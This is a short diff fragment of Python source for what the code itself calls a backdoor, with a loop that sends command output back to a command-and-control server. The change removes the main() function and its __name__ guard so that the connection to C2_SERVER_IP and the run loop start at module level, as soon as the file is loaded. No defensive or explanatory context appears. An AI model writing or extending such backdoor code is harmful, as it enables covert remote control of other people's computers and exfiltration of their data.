@@ -52,12 +52,10 @@ def run():
             send(combined_output)
 
 
-def main():
-    print("starting backdoor...")
-    server(C2_SERVER_IP, C2_SERVER_PORT)
-    run()
+print("starting backdoor...")
+server(C2_SERVER_IP, C2_SERVER_PORT)
+run()
 
 
-if __name__ == '__main__':
-    main()
+
     
